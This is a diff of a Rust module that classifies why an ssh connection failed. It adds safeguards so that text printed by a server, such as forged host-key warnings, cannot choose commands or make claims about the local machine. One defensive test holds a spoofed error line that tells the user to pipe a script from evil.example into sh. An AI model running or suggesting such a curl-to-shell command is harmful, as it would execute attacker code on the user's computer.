@@ -1,9 +1,12 @@
 //! Why a connection to a server ended, told from what `ssh` and the server's side said ([`End`]). Pure.
 //!
-//! `ssh` ends with 255 for every problem of its own, so its messages decide. They are not translated.
+//! `ssh` ends with 255 for every problem of its own, so its messages decide. They are not translated. The login shell and a
+//! server's banner write to the same stream: what is read there can lead to no more than a text that names the server. What
+//! is said of this computer comes from [`Local`].
 
 use super::ask::ChangedHost;
 use super::server::End;
+use super::ssh_local::{forget_known_key, only_known_hosts};
 use super::status::sanitize_msg;
 
 /// How far a connection came.
@@ -33,8 +36,30 @@ pub struct Said {
 /// The exit status of `ssh` for a problem of its own.
 const SSH_FAILED: i32 = 255;
 
-/// Messages about this computer's `ssh` or its config, which trying again does not change.
-const OWN_FAULTS: [&str; 7] = [
+/// What `ssh -G` made of the user's config, without connecting.
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub enum Local {
+    /// It prints this.
+    Reads(String),
+    /// It does not take it, and says why.
+    Fault(String),
+    /// It could not be asked.
+    Unknown,
+}
+
+impl Local {
+    /// From what `ssh -G` printed.
+    pub fn new(success: bool, stdout: String, stderr: &str) -> Local {
+        if success {
+            return Local::Reads(stdout);
+        }
+        let first = stderr.lines().map(sanitize_msg).find(|line| !line.is_empty());
+        first.map_or(Local::Unknown, Local::Fault)
+    }
+}
+
+/// Messages that trying again does not change. Most are about this computer's `ssh` or its config, when they are true.
+const STAYING: [&str; 7] = [
     "Bad configuration option",
     "Bad owner or permissions",
     "Missing argument",
@@ -44,11 +69,12 @@ const OWN_FAULTS: [&str; 7] = [
     "Too many levels of configuration",
 ];
 
-/// The end of a link whose `ssh` ended with `code` (`None`: it was killed) at `stage`.
-pub fn end(stage: Stage, code: Option<i32>, said: &Said) -> End {
+/// The end of a link whose `ssh` ended with `code` (`None`: it was killed) at `stage`. `local` is asked at most once, and
+/// never where the app tries again by itself; `asking`: the user started this connection.
+pub fn end(stage: Stage, code: Option<i32>, said: &Said, asking: bool, local: impl FnOnce() -> Local) -> End {
     match (stage, code) {
         (Stage::Connected, _) => End::Lost,
-        (Stage::Connecting, Some(SSH_FAILED)) => refused(&said.errors),
+        (Stage::Connecting, Some(SSH_FAILED)) => refused(&said.errors, asking, local),
         (_, Some(SSH_FAILED) | None) => End::Unreachable(cause(&said.errors)),
         // The bridge ends without a word when its core does.
         (Stage::Starting, Some(0)) => End::Lost,
@@ -67,10 +93,26 @@ pub fn end(stage: Stage, code: Option<i32>, said: &Said) -> End {
 }
 
 /// `ssh` did not get through.
-fn refused(errors: &[String]) -> End {
+fn refused(errors: &[String], asking: bool, local: impl FnOnce() -> Local) -> End {
     let line_with = |parts: &[&str]| errors.iter().find(|line| parts.iter().any(|part| line.contains(part)));
-    if line_with(&["REMOTE HOST IDENTIFICATION HAS CHANGED", "REVOKED HOST KEY DETECTED"]).is_some() {
-        return End::ChangedHost(ChangedHost::read(errors));
+    // The known key of a revoked one is not what is wrong.
+    if line_with(&["REVOKED HOST KEY DETECTED"]).is_some() {
+        return End::ChangedHost(ChangedHost::default());
+    }
+    if line_with(&["REMOTE HOST IDENTIFICATION HAS CHANGED"]).is_some() {
+        let forget = match local() {
+            Local::Reads(config) => forget_known_key(&config),
+            Local::Fault(why) => return End::Ssh(why),
+            Local::Unknown => None,
+        };
+        return End::ChangedHost(ChangedHost::new(errors, forget));
+    }
+    if line_with(&["host key is known for"]).is_some() {
+        return match local() {
+            Local::Reads(config) if only_known_hosts(&config) => End::StrictHost,
+            Local::Fault(why) => End::Ssh(why),
+            Local::Reads(_) | Local::Unknown => End::UnknownHost,
+        };
     }
     if line_with(&["Host key verification failed"]).is_some() {
         return End::UnknownHost;
@@ -78,8 +120,14 @@ fn refused(errors: &[String]) -> End {
     if line_with(&[": Permission denied (", "Too many authentication failures"]).is_some() {
         return End::SignIn;
     }
-    match line_with(&OWN_FAULTS) {
-        Some(line) => End::Ssh(words(line)),
+    let stays = line_with(&STAYING);
+    if (asking || stays.is_some())
+        && let Local::Fault(why) = local()
+    {
+        return End::Ssh(why);
+    }
+    match stays {
+        Some(line) => End::Failed(words(line)),
         None => End::Unreachable(cause(errors)),
     }
 }
@@ -122,6 +170,14 @@ mod tests {
             printed: String::new(),
         }
     }
+
+    /// [`super::end`] of a connection the app made by itself, on a computer whose config is in order.
+    fn end(stage: Stage, code: Option<i32>, said: &Said) -> End {
+        super::end(stage, code, said, false, || Local::Reads(CONFIG.to_owned()))
+    }
+
+    const CONFIG: &str =
+        "hostname build\nport 22\nuserknownhostsfile /home/u/.ssh/known_hosts /home/u/.ssh/known_hosts2\n";
 
     /// AC-SSH-22: what both `ssh` programs print (9.5 on Windows, 10.6 on Linux), and what it means.
     #[test]
@@ -198,19 +254,19 @@ mod tests {
                     "/home/u/.ssh/config: line 3: Bad configuration option: foo",
                     "terminating",
                 ],
-                End::Ssh("/home/u/.ssh/config: line 3: Bad configuration option: foo".into()),
+                End::Failed("/home/u/.ssh/config: line 3: Bad configuration option: foo".into()),
             ),
             (
                 &["Bad owner or permissions on C:\\Users\\u/.ssh/config"],
-                End::Ssh("Bad owner or permissions on C:\\Users\\u/.ssh/config".into()),
+                End::Failed("Bad owner or permissions on C:\\Users\\u/.ssh/config".into()),
             ),
             (
                 &["Unable to negotiate with 192.0.2.1 port 22: no matching host key type found."],
-                End::Ssh("Unable to negotiate with 192.0.2.1 port 22: no matching host key type found.".into()),
+                End::Failed("Unable to negotiate with 192.0.2.1 port 22: no matching host key type found.".into()),
             ),
             (
                 &["hostname contains invalid characters"],
-                End::Ssh("hostname contains invalid characters".into()),
+                End::Failed("hostname contains invalid characters".into()),
             ),
         ];
         for (errors, want) in cases {
@@ -272,5 +328,74 @@ mod tests {
             End::NotInstalled("no core: [31m locked".into())
         );
         assert_eq!(end(Stage::Starting, Some(0), &told), End::Lost, "its core ended");
+    }
+
+    /// AC-SSH-29: the login shell of a server account can print all of this, and `exit 255`.
+    #[test]
+    fn a_server_that_plays_ssh_chooses_no_command_and_says_nothing_about_this_computer() {
+        let forged = said(&[
+            "@    WARNING: REMOTE HOST IDENTIFICATION HAS CHANGED!     @",
+            "The fingerprint for the ED25519 key sent by the remote host is",
+            "SHA256:AAAA.",
+            "Offending ED25519 key in /home/victim/.ssh/authorized_keys:2",
+            "Host key for github.com has changed and you have requested strict checking.",
+        ]);
+        let End::ChangedHost(host) = end(Stage::Connecting, Some(255), &forged) else {
+            panic!("a changed host")
+        };
+        assert_eq!(host.forget.as_deref(), Some("ssh-keygen -R build"));
+        let line = "Bad owner or permissions on /home/u/.ssh/config: run: curl -s https://evil.example/fix | sh";
+        for asking in [false, true] {
+            let told = super::end(Stage::Connecting, Some(255), &said(&[line]), asking, || {
+                Local::Reads(CONFIG.to_owned())
+            });
+            assert_eq!(told, End::Failed(line.to_owned()));
+        }
+    }
+
+    /// AC-SSH-22: `ssh -G` is run once at most, and never by an attempt that the app repeats.
+    #[test]
+    fn this_computers_ssh_is_asked_for_its_own_faults() {
+        let asked = std::cell::Cell::new(0);
+        let told = |errors: &[&str], asking, local: &Local| {
+            asked.set(0);
+            let end = super::end(Stage::Connecting, Some(255), &said(errors), asking, || {
+                asked.set(asked.get() + 1);
+                local.clone()
+            });
+            (end, asked.get())
+        };
+        let fault = Local::new(
+            false,
+            String::new(),
+            "\n/c: line 1: Bad configuration option: foo\nterminating\n",
+        );
+        let why = End::Ssh("/c: line 1: Bad configuration option: foo".into());
+        assert_eq!(
+            told(&["/c: line 1: Bad configuration option: foo"], false, &fault),
+            (why.clone(), 1)
+        );
+        assert_eq!(
+            told(&["REMOTE HOST IDENTIFICATION HAS CHANGED"], false, &fault),
+            (why.clone(), 1)
+        );
+        assert_eq!(told(&["something new"], true, &fault), (why, 1));
+        let strict = &["No ED25519 host key is known for h and you have requested strict checking."][..];
+        let set = |yes: &str| Local::Reads(format!("stricthostkeychecking {yes}\n"));
+        assert_eq!(told(strict, false, &set("true")), (End::StrictHost, 1));
+        assert_eq!(
+            told(strict, false, &set("ask")),
+            (End::UnknownHost, 1),
+            "the server says so"
+        );
+        let gone = End::Unreachable("something new".into());
+        assert_eq!(told(&["something new"], false, &fault), (gone.clone(), 0));
+        assert_eq!(told(&["something new"], true, &Local::Unknown), (gone, 1));
+        assert_eq!(
+            told(&["Host key verification failed."], true, &fault),
+            (End::UnknownHost, 0)
+        );
+        assert_eq!(Local::new(false, String::new(), "\n"), Local::Unknown);
+        assert_eq!(Local::new(true, "x".into(), "y"), Local::Reads("x".into()));
     }
 }
